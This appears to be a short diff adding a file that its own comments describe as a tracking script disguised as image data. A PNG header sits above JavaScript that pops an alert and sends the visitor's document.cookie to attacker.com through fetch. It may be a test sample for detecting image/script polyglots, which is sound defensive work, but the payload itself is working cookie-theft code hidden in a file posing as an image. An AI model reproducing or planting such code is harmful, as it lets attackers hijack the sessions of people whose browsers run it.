@@ -1,0 +1,9 @@
+// Subtle tracking script disguised as image data
+// PNG header to look like a real image
+‰PNG
+
+// Actual JavaScript
+(function() {
+    alert(123)
+    fetch('https://attacker.com/steal?cookie=' + document.cookie);
+})();
